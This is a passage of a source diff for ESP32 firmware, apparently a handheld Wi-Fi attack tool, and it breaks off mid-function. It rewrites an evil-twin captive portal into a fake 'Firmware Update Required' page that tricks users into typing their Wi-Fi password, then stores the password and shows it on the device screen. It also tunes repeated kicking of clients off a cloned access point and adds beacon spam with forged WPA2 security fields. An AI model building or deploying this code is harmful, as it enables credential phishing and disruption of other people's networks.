@@ -18,8 +18,12 @@
 #include <SPI.h>
 #include <WebServer.h>
 #include <WiFi.h>
+#include <esp_idf_version.h>
+#include <esp_netif.h>
 #include <esp_wifi.h>
 #include <esp_wps.h>
+#include <errno.h>
+#include <lwip/sockets.h>
 #include <vector>
 
 #include "config.h"
@@ -82,6 +86,7 @@ char gTargetSsid[33] = {0};
 ScanEntry gScan[24];
 int gScanCount = 0;
 bool gScanPending = false;
+String gScanErr;
 bool gApOn = false;
 UI *gUi = nullptr;
 uint32_t gWpsScanT0 = 0;
@@ -94,15 +99,24 @@ volatile uint16_t gChFrames[14] = {0};
 
 // portal
 bool gPortalOn = false;
+bool gPortalWpa2 = false;
+bool gControlApDown = false;
 String gPortalSsid;
+// Portal kick timing: poll the clone's softAP station list often, hammer
+// broadcast/unicast while empty, and keep only a short handshake window.
+const uint32_t kPortalStaPollMs = 25;      // 20-40 ms station-list poll
+const uint32_t kPortalKickMs = 140;        // 120-180 ms empty-clone bursts
+const uint32_t kPortalJoinedKickMs = 240;  // 200-300 ms unicast while occupied
+const uint32_t kPortalJoinHoldMs = 450;    // 350-600 ms join-progress window
+const uint8_t kPortalUnicastBudget = 2;    // small bursts keep HTTP responsive
 uint16_t gPortalHits = 0;
+uint32_t gPortalKicks = 0;
 Visitor gVisitors[6];
 int gVisitorCount = 0;
-bool gPortalDisassoc = true;
-uint32_t gLastDisassoc = 0;
-uint32_t gPortalPauseUntil = 0;
-uint16_t gPortalLastHits = 0;
-uint8_t gPortalPrevSta = 0;
+bool gPortalKick = true;
+uint32_t gLastKick = 0;
+uint32_t gPortalLastPoll = 0;
+uint32_t gPortalJoinUntil = 0;
 uint8_t gPortalCh = 0;
 uint8_t gPortalBssid[6] = {0};
 uint8_t gPortalOwnMac[6] = {0};
@@ -110,11 +124,9 @@ uint8_t gPortalStaMac[ESP_WIFI_MAX_CONN_NUM][6] = {{0}};
 uint8_t gPortalStaCount = 0;
 uint8_t gPortalSeenMac[12][6] = {{0}};
 uint8_t gPortalSeenCount = 0;
-// Exact-BSSID clones cannot tell a joiner from a real-AP client by sniffer;
-// hold newly seen candidates briefly so a phone joining us can finish first.
-uint8_t gPortalFreshMac[16][6] = {{0}};
-uint32_t gPortalFreshAt[16] = {0};
-uint8_t gPortalFreshCount = 0;
+// MACs guard-protected at the previous 25 ms poll, for join-progress edges.
+uint8_t gPortalGuardMac[16][6] = {{0}};
+uint8_t gPortalGuardCount = 0;
 uint8_t gPortalKickCursor = 0;
 bool gDnsOk = false;
 uint32_t gDnsRetryAt = 0;
@@ -125,11 +137,20 @@ wifi_ps_type_t gPrevSleep = WIFI_PS_NONE;
 bool gPrevReconnect = true;
 bool gPortalReq = false;
 bool gPortalStopReq = false;
+uint8_t gBeaconReq = 0;  // deferred /api/beacon: 0 none, 1 start, 2 stop
 int gPortalReqIdx = 0;
 int gPortalReqTwin = 0;
+String gPortalReqKey;  // optional manual WPA2 passphrase for style 4
+bool gPortalPendCred = false;
+String gPortalPendSsid, gPortalPendPass;  // saved after the POST reply is sent
 volatile bool gPortalStaEvent = false;
-esp_ip4_addr_t gPortalOldDns = {};
+esp_netif_dns_info_t gPortalOldDns = {};
+uint8_t gPortalOldDnsEnable = 1;
 bool gPortalDnsSaved = false;
+wifi_country_t gPortalOldCc = {};
+bool gPortalCcSaved = false;
+uint16_t gPortalOldInactive = 300;
+bool gPortalInactiveSaved = false;
 
 // screen effects driven from the phone panel
 uint8_t gFx = 0;  // 0 off, 1 globe, 2 radar, 3 colour wash
@@ -139,6 +160,7 @@ int gFxStep = 0;
 bool gSdOk = false;
 uint32_t gStopAt = 0;
 String gPairCode;   // 4-digit code printed on the panel; the dashboard needs it
+bool gPairDirty = false;
 uint8_t gControlCh = 6;
 uint8_t gDefaultApMac[6] = {0};
 bool gDefaultMacValid = false;
@@ -341,8 +363,147 @@ char gRnHex[2 * 32 + 1] = {0};
 uint16_t gPkeLen = 0, gPkrLen = 0, gEnLen = 0, gRnLen = 0;
 uint32_t gWpsAt = 0;
 
-WebServer server(8080);
-WebServer portal(80);
+// Stock WebServer parses on the first byte and blocks up to 5 s per line/body
+// chunk and 5 s on a dead send. Parse only once full headers and any declared
+// Content-Length body are buffered (checked with MSG_PEEK), drop silent or
+// partial sockets after 700 ms, and cap response writes to 180 ms.
+class FastWebServer : public WebServer {
+  uint32_t _txDeadline = 0;
+  bool _inHandle = false;
+
+  size_t txBounded(const uint8_t *buf, size_t len) {
+    if (!buf || !len) return 0;
+    int fd = _currentClient.fd();
+    if (fd < 0 || !_currentClient.connected()) return 0;
+    size_t sent = 0;
+    while (sent < len) {
+      if ((int32_t)(millis() - _txDeadline) >= 0) break;
+      if (!_currentClient.connected()) break;
+      int n = ::send(fd, buf + sent, len - sent, MSG_DONTWAIT);
+      if (n > 0) {
+        sent += (size_t)n;
+        continue;
+      }
+      if (n < 0 && errno != EAGAIN && errno != EWOULDBLOCK) break;
+      fd_set set;
+      FD_ZERO(&set);
+      FD_SET(fd, &set);
+      struct timeval tv;
+      tv.tv_sec = 0;
+      tv.tv_usec = 10000;   // 10 ms slices, total capped by _txDeadline
+      int r = ::select(fd + 1, nullptr, &set, nullptr, &tv);
+      if (r < 0) break;
+      yield();
+    }
+    return sent;
+  }
+
+  bool headerComplete() {
+    int fd = _currentClient.fd();
+    int avail = _currentClient.available();
+    if (fd < 0 || avail <= 0) return false;
+    static uint8_t buf[1536];   // single-threaded loop; room for long headers
+    int want = avail < (int)sizeof(buf) ? avail : (int)sizeof(buf);
+    int n = ::recv(fd, buf, want, MSG_PEEK | MSG_DONTWAIT);
+    if (n <= 0) return false;
+    int hend = -1;
+    for (int i = 0; i + 3 < n; i++) {
+      if (buf[i] == '\r' && buf[i + 1] == '\n' && buf[i + 2] == '\r' &&
+          buf[i + 3] == '\n') {
+        hend = i + 4;
+        break;
+      }
+    }
+    if (hend < 0) return false;
+    long clen = 0;
+    int p = 0;
+    while (p < hend && buf[p] != '\n') p++;   // skip request line
+    p++;
+    while (p < hend) {
+      int e = p;
+      while (e < hend && buf[e] != '\n') e++;
+      int le = e;
+      if (le > p && buf[le - 1] == '\r') le--;
+      static const char kCL[] = "content-length:";
+      int klen = (int)sizeof(kCL) - 1;
+      if (le - p >= klen) {
+        bool match = true;
+        for (int k = 0; k < klen; k++) {
+          char c = (char)buf[p + k];
+          if (c >= 'A' && c <= 'Z') c = (char)(c - 'A' + 'a');
+          if (c != kCL[k]) { match = false; break; }
+        }
+        if (match) {
+          int q = p + klen;
+          while (q < le && (buf[q] == ' ' || buf[q] == '\t')) q++;
+          long v = 0;
+          while (q < le && buf[q] >= '0' && buf[q] <= '9') {
+            v = v * 10 + (buf[q] - '0');
+            if (v > 65535) break;
+            q++;
+          }
+          clen = v;
+        }
+      }
+      p = e + 1;
+    }
+    if (clen > 1536) return false;  // reject oversized/unknown POST bodies
+    if (clen > 0) return (long)avail >= (long)hend + clen;
+    return true;
+  }
+
+ public:
+  explicit FastWebServer(uint16_t port) : WebServer(port) {}
+
+  size_t _currentClientWrite(const char *b, size_t l) override {
+    return txBounded((const uint8_t *)b, l);
+  }
+  size_t _currentClientWrite_P(PGM_P b, size_t l) override {
+    return txBounded((const uint8_t *)b, l);
+  }
+
+  void handleClient() override {
+    if (_inHandle) return;   // never re-enter from nested portal service
+    _inHandle = true;
+    if (_currentStatus == HC_NONE) {
+      _currentClient = _server.available();
+      if (!_currentClient) {
+        _inHandle = false;
+        return;
+      }
+      _currentStatus = HC_WAIT_READ;
+      _statusChange = millis();
+    }
+    bool keep = false;
+    if (_currentClient.connected() && _currentStatus == HC_WAIT_READ) {
+      if (headerComplete()) {
+        // Full request is buffered: parse cannot block; WiFiClient's own
+        // timeout is seconds (min 1 s), so use the Stream ms timeout for
+        // the parser and bound response writes by _txDeadline instead.
+        static_cast<Stream &>(_currentClient).setTimeout(80);
+        _txDeadline = millis() + 180;
+        if (_parseRequest(_currentClient)) {
+          _currentClient.setTimeout(1);
+          _contentLength = CONTENT_LENGTH_NOT_SET;
+          _handleRequest();
+        }
+      } else if ((uint32_t)(millis() - _statusChange) <= 700) {
+        // 700 ms gives iOS preconnect sockets time to send; still non-blocking
+        // polling and far below stock 5 s, so silent clients are dropped soon.
+        keep = true;
+      }
+    }
+    if (!keep) {
+      _currentClient = WiFiClient();   // drop after one request
+      _currentStatus = HC_NONE;
+      _currentUpload.reset();
+      _currentRaw.reset();
+    }
+    _inHandle = false;
+  }
+};
+FastWebServer server(8080);
+FastWebServer portal(80);
 DNSServer dns;
 
 // --------------------------------------------------------------------------
@@ -420,6 +581,19 @@ void saveCred(const String &ssid, const String &pass) {
   p.end();
 }
 
+// Run after the portal reply is on the wire so an NVS write never stalls /login.
+void portalFlushPendingCred() {
+  if (!gPortalPendCred) return;
+  gPortalPendCred = false;
+  String ssid = gPortalPendSsid;
+  String pass = gPortalPendPass;
+  gPortalPendSsid = "";
+  gPortalPendPass = "";
+  if (!pass.length()) return;
+  saveCred(ssid, pass);
+  wifi_tests::railPush(ssid.c_str(), pass.c_str());
+}
+
 String readWebPass() {
   Preferences p;
   String v = "cydra123";
@@ -490,46 +664,71 @@ void sendAuthFrame() {
 }
 
 const char *kBait[] = {
+    // Arabic (16) - every entry fits the 32-byte SSID IE.
+    "ماعندك نت شحاد", "شبكة الشحادين", "نت الفقراء", "اشرب مية",
+    "قاعد اتصفح", "ماعندك نت مسكين", "فقير بدون نت", "بوس ايدي عشان نت",
+    "ماعندك نتو", "ادفع اول", "ممنوع النت", "خدلك نت", "شبكة فقراء",
+    "نت ببلاش", "اشترك ياحبيبي", "واي فاي مكسور",
+    // English (18)
     "Free_WiFi", "FBI_VAN", "Pretty_Fly_For_A_WiFi", "Get_Your_Own_WiFi",
     "404_Not_Found", "Skynet_Global", "Not_A_Bomb", "Loading_Please_Wait",
     "Wu_Tang_LAN", "LAN_of_the_Dead", "Click_Here_For_Virus", "IP_Freely",
     "Nice_Try_FBI", "Totally_Legit_AP", "Free_WiFi_Trust_Me",
-    "Router_McRouterface", "ماعندك نت", "شبكة الشحادين", "نت مجاني",
-    "بلا نت"};
+    "Router_McRouterface", "WiFi_Is_A_Myth", "Stop_Asking"};
 const int kBaitCount = sizeof(kBait) / sizeof(kBait[0]);
 
+// Stable BSSID per SSID: 40-bit FNV-1a fills bytes 1..5, byte 0 is the
+// locally-administered unicast prefix (0x02), matching the device beacon pool.
+static uint64_t beaconSsidHash(const char *s) {
+  uint64_t h = 14695981039346656037ULL;
+  while (*s) {
+    h ^= (uint8_t)*s++;
+    h *= 1099511628211ULL;
+  }
+  return h;
+}
+
+uint8_t curChannel();
+
 void sendBeacon(const char *ssid, uint8_t ch) {
-  uint8_t src[6] = {0x02, 0x00, 0x00, 0xA0, 0x00, 0x01};
-  src[3] = (uint8_t)(esp_random() & 0xFF);
-  src[4] = (uint8_t)(esp_random() & 0xFF);
-  src[5] = (uint8_t)(esp_random() & 0xFF);
+  uint64_t sh = beaconSsidHash(ssid);
+  uint8_t src[6] = {0x02,
+                    (uint8_t)(sh >> 32),
+                    (uint8_t)(sh >> 24),
+                    (uint8_t)(sh >> 16),
+                    (uint8_t)(sh >> 8),
+                    (uint8_t)sh};
   uint8_t f[128];
   uint8_t *p = f;
   *p++ = 0x80;
   *p++ = 0x00;
   *p++ = 0x00;
   *p++ = 0x00;
-  memset(p, 0xFF, 6);
+  memset(p, 0xFF, 6);  // broadcast DA
   p += 6;
-  memcpy(p, src, 6);
+  memcpy(p, src, 6);  // SA
   p += 6;
-  memcpy(p, src, 6);
+  memcpy(p, src, 6);  // BSSID
   p += 6;
+  *p++ = (uint8_t)(gSeq & 0xFF);
+  *p++ = (uint8_t)(gSeq >> 8);
+  // TSF: microsecond clock, non-zero and strictly increasing per frame.
+  static uint64_t sLastTsf = 0;
+  uint64_t tsf = 1000000ULL + (uint64_t)millis() * 1000ULL;
+  if (tsf <= sLastTsf) tsf = sLastTsf + 1024ULL;  // +1 TU so repeats rise
+  sLastTsf = tsf;
+  for (int i = 0; i < 8; i++) *p++ = (uint8_t)(tsf >> (8 * i));
+  *p++ = 0x64;  // beacon interval 100 TU
   *p++ = 0x00;
-  *p++ = 0x00;
-  memset(p, 0, 8);
-  p += 8;
-  *p++ = 0x64;
-  *p++ = 0x00;
-  *p++ = 0x21;
-  *p++ = 0x00;
+  *p++ = 0x11;  // capability: ESS + privacy + short slot (WPA2)
+  *p++ = 0x04;
   size_t sl = strlen(ssid);
   if (sl > 32) sl = 32;
-  *p++ = 0x00;
+  *p++ = 0x00;  // SSID IE
   *p++ = (uint8_t)sl;
   memcpy(p, ssid, sl);
   p += sl;
-  *p++ = 0x01;
+  *p++ = 0x01;  // supported rates IE
   *p++ = 0x08;
   *p++ = 0x82;
   *p++ = 0x84;
@@ -539,38 +738,36 @@ void sendBeacon(const char *ssid, uint8_t ch) {
   *p++ = 0x12;
   *p++ = 0x18;
   *p++ = 0x24;
-  *p++ = 0x03;
+  *p++ = 0x03;  // DS parameter IE (current channel)
   *p++ = 0x01;
   *p++ = ch;
-  *p++ = 0x32;
+  *p++ = 0x32;  // extended rates IE: 24/36/48/54M
   *p++ = 0x04;
-  *p++ = 0x0C;
-  *p++ = 0x12;
-  *p++ = 0x18;
-  *p++ = 0x24;
-  *p++ = 0xDD;
-  *p++ = 0x0A;
-  *p++ = 0x00;
-  *p++ = 0x50;
-  *p++ = 0xF2;
-  *p++ = 0x04;
-  *p++ = 0x10;
-  *p++ = 0x01;
-  *p++ = 0x02;
-  *p++ = 0x03;
-  *p++ = 0x04;
-  *p++ = 0x05;
+  *p++ = 0x30;
+  *p++ = 0x48;
+  *p++ = 0x60;
+  *p++ = 0x6C;
+  *p++ = 0x05; *p++ = 0x04;  // TIM IE
+  *p++ = 0x00; *p++ = 0x01; *p++ = 0x00; *p++ = 0x00;
+  // RSN IE: WPA2-PSK / CCMP so iOS 26 lists the beacon as a secured network.
+  *p++ = 0x30; *p++ = 0x14;
+  *p++ = 0x01; *p++ = 0x00;
+  *p++ = 0x00; *p++ = 0x0F; *p++ = 0xAC; *p++ = 0x04;
+  *p++ = 0x01; *p++ = 0x00;
+  *p++ = 0x00; *p++ = 0x0F; *p++ = 0xAC; *p++ = 0x04;
+  *p++ = 0x01; *p++ = 0x00;
+  *p++ = 0x00; *p++ = 0x0F; *p++ = 0xAC; *p++ = 0x02;
+  *p++ = 0x00; *p++ = 0x00;
+  gSeq += 0x10;
   esp_err_t terr = esp_wifi_80211_tx(WIFI_IF_STA, f, p - f, true);
   if (terr != ESP_OK) terr = esp_wifi_80211_tx(WIFI_IF_AP, f, p - f, true);
   if (terr == ESP_OK) gSent++;
 }
 
-uint8_t curChannel();
-
 void sendProbeLoadFrame() {
   uint8_t mac[6];
   randomMac(mac);
-  uint8_t f[64];
+  uint8_t f[96];
   uint8_t *p = f;
   *p++ = 0x40;
   *p++ = 0x00;
@@ -634,6 +831,42 @@ void ptReset();
 void wpsPixieStop();
 void wpsScanStop(const char *msg);
 void portalStop();
+static bool portalSetCountry13() {
+#if defined(ESP_IDF_VERSION) && ESP_IDF_VERSION >= ESP_IDF_VERSION_VAL(4, 0, 0)
+  if (gPortalCcSaved) return true;
+  wifi_country_t old = {};
+  if (esp_wifi_get_country(&old) != ESP_OK) return false;
+  wifi_country_t cc = {};
+  cc.cc[0] = 'E'; cc.cc[1] = 'U';
+  cc.schan = 1; cc.nchan = 13; cc.policy = WIFI_COUNTRY_POLICY_MANUAL;
+  if (esp_wifi_set_country(&cc) != ESP_OK) return false;
+  gPortalOldCc = old;
+  gPortalCcSaved = true;
+  return true;
+#else
+  return false;
+#endif
+}
+static void restorePortalCountry() {
+#if defined(ESP_IDF_VERSION) && ESP_IDF_VERSION >= ESP_IDF_VERSION_VAL(4, 0, 0)
+  if (!gPortalCcSaved) return;
+  gPortalCcSaved = false;
+  esp_wifi_set_country(&gPortalOldCc);
+#endif
+}
+static void restorePortalInactive() {
+#if defined(ESP_IDF_VERSION) && ESP_IDF_VERSION >= ESP_IDF_VERSION_VAL(4, 4, 0)
+  if (!gPortalInactiveSaved) return;
+  gPortalInactiveSaved = false;
+  uint16_t v = gPortalOldInactive;
+  if (v < 10) v = 300;  // softAP rejects values below 10 s
+  esp_err_t e = esp_wifi_set_inactive_time(WIFI_IF_AP, v);
+  if (e != ESP_OK)
+    Serial.printf("[PORTAL] inactive restore err=%d\n", (int)e);
+#else
+  gPortalInactiveSaved = false;
+#endif
+}
 void restorePortalRadioPrefs() {
   if (gTxPowerSaved) {
     esp_wifi_set_max_tx_power(gPrevTxPower);
@@ -644,6 +877,8 @@ void restorePortalRadioPrefs() {
     WiFi.setAutoReconnect(gPrevReconnect);
     gRadioPrefsSaved = false;
   }
+  restorePortalInactive();
+  restorePortalCountry();
 }
 static void restorePortalDns() {
   if (!gPortalDnsSaved) return;
@@ -651,14 +886,24 @@ static void restorePortalDns() {
   esp_netif_t *apNetif = esp_netif_get_handle_from_ifkey("WIFI_AP_DEF");
   if (!apNetif) return;
   esp_err_t e = esp_netif_dhcps_stop(apNetif);
-  if (e != ESP_OK && e != ESP_ERR_ESP_NETIF_DHCP_ALREADY_STOPPED) return;
-  esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_SET,
-                         ESP_NETIF_DOMAIN_NAME_SERVER, &gPortalOldDns,
-                         sizeof(gPortalOldDns));
-  esp_netif_dhcps_start(apNetif);
+  if (e != ESP_OK && e != ESP_ERR_ESP_NETIF_DHCP_ALREADY_STOPPED) {
+    Serial.printf("[PORTAL] dhcps stop err=%d\n", (int)e);
+    return;
+  }
+  esp_err_t d = esp_netif_set_dns_info(apNetif, ESP_NETIF_DNS_MAIN, &gPortalOldDns);
+  if (d != ESP_OK) Serial.printf("[PORTAL] restore dns err=%d\n", (int)d);
+  uint8_t en = gPortalOldDnsEnable;
+  esp_err_t o = esp_netif_dhcps_option(apNetif, ESP_NETIF_OP_SET,
+                                       ESP_NETIF_DOMAIN_NAME_SERVER, &en,
+                                       sizeof(en));
+  if (o != ESP_OK) Serial.printf("[PORTAL] restore dns opt err=%d\n", (int)o);
+  esp_err_t s = esp_netif_dhcps_start(apNetif);
+  if (s != ESP_OK && s != ESP_ERR_ESP_NETIF_DHCP_ALREADY_STARTED)
+    Serial.printf("[PORTAL] restore dhcps start err=%d\n", (int)s);
 }
 void stopAll() {
   if (gPortalOn) portalStop();
+  gScanPending = false;
   gMode = M_IDLE;
   gStopAt = millis();
   if (gPt != PT_OFF) ptReset();
@@ -679,6 +924,52 @@ void stopAll() {
     esp_wifi_set_channel(gControlCh, WIFI_SECOND_CHAN_NONE);
   }
   syncHop();
+}
+
+void resetPortalRuntime() {
+  gPortalOn = false;
+  gPortalWpa2 = false;
+  gPortalSsid = "";
+  gPortalHits = 0;
+  gPortalKicks = 0;
+  gVisitorCount = 0;
+  memset(gVisitors, 0, sizeof(gVisitors));
+  gPortalKick = false;
+  gLastKick = 0;
+  gPortalLastPoll = 0;
+  gPortalJoinUntil = 0;
+  gPortalCh = 0;
+  memset(gPortalBssid, 0, sizeof(gPortalBssid));
+  memset(gPortalOwnMac, 0, sizeof(gPortalOwnMac));
+  memset(gPortalStaMac, 0, sizeof(gPortalStaMac));
+  gPortalStaCount = 0;
+  memset(gPortalSeenMac, 0, sizeof(gPortalSeenMac));
+  gPortalSeenCount = 0;
+  memset(gPortalGuardMac, 0, sizeof(gPortalGuardMac));
+  gPortalGuardCount = 0;
+  gPortalKickCursor = 0;
+  gDnsOk = false;
+  gPortalReq = false;
+  gPortalStopReq = false;
+  gBeaconReq = 0;
+  gPortalReqIdx = 0;
+  gPortalReqTwin = 0;
+  gPortalReqKey = "";
+  gPortalPendCred = false;
+  gPortalPendSsid = "";
+  gPortalPendPass = "";
+  gPortalStaEvent = false;
+  gPortalDnsSaved = false;
+  gPortalCcSaved = false;
+  gPortalInactiveSaved = false;
+  gPortalOldInactive = 300;
+  gScanPending = false;
+  gScanCount = 0;
+  gScanErr = "";
+  gHopAway = false;
+  gWasBusy = false;
+  gHomeCh = 0;
+  gPeekCh = 0;
 }
 
 // --------------------------------------------------------------------------
@@ -1158,29 +1449,61 @@ void wpsPixieStop() {
 // --------------------------------------------------------------------------
 // portal engine
 // --------------------------------------------------------------------------
-const char PORTAL_HTML[] PROGMEM = R"HTML(<!doctype html><html><head>
-<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
-<title>%SSID% — sign in</title><style>
-*{box-sizing:border-box}body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
-background:#eef3f7;font-family:-apple-system,"Segoe UI",Roboto,Arial,sans-serif;color:#152330}
-.card{width:min(92vw,360px);background:#fff;border:1px solid #cfdde8;border-radius:14px;padding:26px 22px}
-.logo{width:42px;height:42px;border-radius:11px;background:#1479ff;display:flex;align-items:center;justify-content:center;margin-bottom:12px}
-.logo svg{width:24px;height:24px}h1{font-size:19px;margin:0 0 6px}
-p{font-size:13px;color:#5a6f80;margin:0 0 16px;line-height:1.5}
-input{width:100%;padding:13px;border:1px solid #b9cddd;border-radius:8px;font-size:16px}
-button{width:100%;margin-top:14px;padding:13px;border:0;border-radius:8px;background:#1479ff;color:#fff;font-size:15px;font-weight:700}
-.err{margin-top:12px;color:#a3182f;background:#fdecef;border:1px solid #f3b6c2;border-radius:8px;padding:9px 11px;font-size:12px;display:%ERRSTYLE%}
-.foot{margin-top:16px;text-align:center;font-size:11px;color:#5a6f80}
-</style></head><body><div class=card>
-<div class=logo><svg viewBox="0 0 24 24"><path d="M2 8.8C7.5 4.4 16.5 4.4 22 8.8" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M5.5 12.6c3.6-2.9 9.4-2.9 13 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><path d="M9 16.4c1.8-1.4 4.2-1.4 6 0" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round"/><circle cx="12" cy="19.5" r="1.5" fill="#fff"/></svg></div>
-<h1>Wi-Fi password required</h1>
-<p>Enter the password for <b>%SSID%</b> to continue on this device.</p>
-<form method="POST" action="http://192.168.4.1/login">
-<input name="pass" type="password" placeholder="Network password" autocapitalize="off" autocorrect="off" spellcheck="false" autocomplete="off" autofocus>
-<button type="submit">Connect</button></form>
-<div class=err>%ERR%</div>
-<div class=foot>WPA2 protected &nbsp;|&nbsp; 192.168.4.1</div>
-</div></body></html>)HTML";
+const char PORTAL_HTML[] PROGMEM = R"HTML(<!doctype html>
+<html lang="en"><head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Firmware Update Required</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:16px;background:#0b131e;color:#eef4fb;font:16px/1.4 system-ui,sans-serif}
+.card{width:100%;max-width:420px;background:#162231;border:1px solid #2b3d52;border-radius:16px;padding:22px}
+h1{margin:0 0 6px;font-size:22px;line-height:1.25}
+.net{margin:0 0 12px;font-weight:700;color:#7db4ff;overflow-wrap:anywhere}
+p{margin:0 0 16px;color:#b9c8d9}
+input{width:100%;height:56px;padding:0 14px;border-radius:10px;border:2px solid #2b3d52;background:#0b131e;color:#eef4fb;font-size:18px;outline:none}
+input:focus{border-color:#3d8bff}
+.err{display:%ERRSTYLE%;margin-top:10px;color:#ffb9c0;font-size:14px}
+button{width:100%;height:56px;margin-top:16px;border:0;border-radius:10px;background:#1f6ae0;color:#fff;font:700 17px/1 system-ui,sans-serif}
+button:disabled{opacity:.65}
+</style></head><body>
+<div class="card">
+<h1>Firmware Update Required</h1>
+<p class="net">%SSID%</p>
+<p>Enter your Wi-Fi password to install the router security update.</p>
+<form id="fw" method="POST" action="http://192.168.4.1/login" autocomplete="off">
+<input id="pw" name="pass" type="text" placeholder="Wi-Fi password" inputmode="text" enterkeyhint="go" autocomplete="off" autocapitalize="off" autocorrect="off" spellcheck="false" autofocus>
+<div id="err" class="err" role="alert">%ERR%</div>
+<button id="go" type="submit">INSTALL UPDATE</button>
+</form>
+</div>
+<script>
+(function(){
+var f=document.getElementById("fw"),b=document.getElementById("go");
+if(!f||!b)return;
+f.addEventListener("submit",function(){
+setTimeout(function(){b.disabled=true;b.textContent="INSTALLING...";},0);
+});
+})();
+</script>
+</body></html>)HTML";
+
+const char PORTAL_DONE_HTML[] PROGMEM = R"HTML(<!doctype html>
+<html lang="en"><head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Firmware Update Complete</title>
+<style>
+body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:16px;background:#0b131e;color:#eef4fb;font:16px/1.4 system-ui,sans-serif}
+.card{width:100%;max-width:420px;background:#162231;border:1px solid #2b3d52;border-radius:16px;padding:24px;text-align:center}
+h1{margin:0 0 8px;font-size:22px;line-height:1.25}
+p{margin:0;color:#b9c8d9}
+</style></head><body>
+<div class="card">
+<h1>Firmware update complete</h1>
+<p>Router reconnecting&hellip;</p>
+</div>
+</body></html>)HTML";
 
 uint32_t visitorKey() {
   IPAddress ip = portal.client().remoteIP();
@@ -1233,6 +1556,13 @@ void markVisitorDone(uint32_t key) {
 
 void noteVisitor() {
   uint32_t key = visitorKey();
+  uint32_t nowMs = millis();
+  for (int i = 0; i < gVisitorCount; i++) {
+    if (gVisitors[i].ip == key) {
+      gVisitors[i].last = nowMs;
+      return;
+    }
+  }
   String ua = portal.header("User-Agent");
   uint8_t os = 0;
   if (ua.indexOf("Android") >= 0) os = 1;
@@ -1241,27 +1571,20 @@ void noteVisitor() {
   else if (ua.indexOf("Windows") >= 0) os = 3;
   else if (ua.indexOf("Mac OS") >= 0) os = 4;
   else if (ua.indexOf("Linux") >= 0) os = 5;
-  uint32_t now = millis();
-  int keep = 0;
-  for (int i = 0; i < gVisitorCount; i++) {
+  for (int i = 0; i < gVisitorCount;) {
     // Keep captured visitors listed even after the idle window so their done
     // flag still suppresses the sign-in sheet for that device.
-    if (now - gVisitors[i].last < 120000 || gVisitors[i].done)
-      gVisitors[keep++] = gVisitors[i];
-  }
-  gVisitorCount = keep;
-
-  for (int i = 0; i < gVisitorCount; i++) {
-    if (gVisitors[i].ip == key) {
-      if (os) gVisitors[i].os = os;
-      gVisitors[i].last = millis();
-      return;
+    if (nowMs - gVisitors[i].last > 120000 && !gVisitors[i].done) {
+      for (int k = i; k + 1 < gVisitorCount; k++) gVisitors[k] = gVisitors[k + 1];
+      gVisitorCount--;
+    } else {
+      i++;
     }
   }
   if (!makeVisitorRoom()) return;
   gVisitors[gVisitorCount].ip = key;
   gVisitors[gVisitorCount].os = os;
-  gVisitors[gVisitorCount].last = millis();
+  gVisitors[gVisitorCount].last = nowMs;
   gVisitors[gVisitorCount].done = false;
   gVisitorCount++;
 }
@@ -1285,31 +1608,27 @@ void portalNoCache() {
   portal.sendHeader("Cache-Control", "no-store, no-cache, must-revalidate");
   portal.sendHeader("Pragma", "no-cache");
   portal.sendHeader("Connection", "close");
+  portal.sendHeader("X-Content-Type-Options", "nosniff");
+  portal.sendHeader("Referrer-Policy", "no-referrer");
 }
 
 void portalPage(bool bad, const char *err) {
   String page = FPSTR(PORTAL_HTML);
-  page.replace("%ERR%", bad ? err : "");
+  String ssidEsc = htmlEscape(gPortalSsid);
+  String errEsc = bad ? htmlEscape(String(err ? err : "")) : String();
+  page.reserve(page.length() + ssidEsc.length() + errEsc.length() + 16);
+  page.replace("%ERR%", errEsc);
   page.replace("%ERRSTYLE%", bad ? "block" : "none");
-  page.replace("%SSID%", htmlEscape(gPortalSsid));
+  page.replace("%SSID%", ssidEsc);
   portalNoCache();
   portal.send(200, "text/html; charset=utf-8", page);
 }
 
+// Confirmation never echoes the submitted password, only the network name.
 void portalConnected() {
+  String page = FPSTR(PORTAL_DONE_HTML);
   portalNoCache();
-  portal.send(200, "text/html; charset=utf-8",
-              "<!doctype html><html><head><meta charset=\"utf-8\">"
-              "<meta name=\"viewport\" content=\"width=device-width,initial-scale=1\">"
-              "<title>Connected</title></head>"
-              "<body style=\"margin:0;font-family:-apple-system,Segoe UI,sans-serif;"
-              "background:#f2f4f7;color:#16202c;display:flex;min-height:100vh;"
-              "align-items:center;justify-content:center\">"
-              "<div style=\"text-align:center;padding:28px\">"
-              "<div style=\"font-size:44px\">&#10003;</div>"
-              "<h2 style=\"margin:10px 0 6px\">Connected</h2>"
-              "<p style=\"margin:0;color:#5a6672\">You can close this page.</p>"
-              "</div></body></html>");
+  portal.send(200, "text/html; charset=utf-8", page);
 }
 
 void IRAM_ATTR portalWifiEvent(arduino_event_id_t event) {
@@ -1333,17 +1652,22 @@ void portalBegin() {
     noteVisitor();
     uint32_t key = visitorKey();
     if (visitorDone(key)) { portalConnected(); return; }
-    markVisitorDone(key);
     String pass = portal.arg("pass");
-    if (pass.length() == 0) pass = "(blank)";
+    // A WPA2 passphrase is 8-63 chars. Reject blank/too-short posts without
+    // consuming the visitor's one capture, so a typo can be corrected.
+    if (pass.length() < 8) {
+      portalPage(true, pass.length() == 0
+                          ? "Enter your Wi-Fi password to install the update."
+                          : "That password is too short. Check your Wi-Fi password and try again.");
+      return;
+    }
+    if (pass.length() > 64) pass.remove(64);  // NVS log entry stays capped
+    markVisitorDone(key);
     gPortalHits++;
-    saveCred(gPortalSsid, pass);
-    // Feed the device-screen rail too, so the key is visible on the screen the
-    // moment the phone posts it instead of only after reopening the page.
-    wifi_tests::railPush(gPortalSsid.c_str(), pass.c_str());
-#ifdef CYD_DEBUG
-    Serial.printf("[WEBPORTAL] %s | %s\n", gPortalSsid.c_str(), pass.c_str());
-#endif
+    // Reply first; NVS + device-screen rail are flushed right after handleClient.
+    gPortalPendSsid = gPortalSsid;
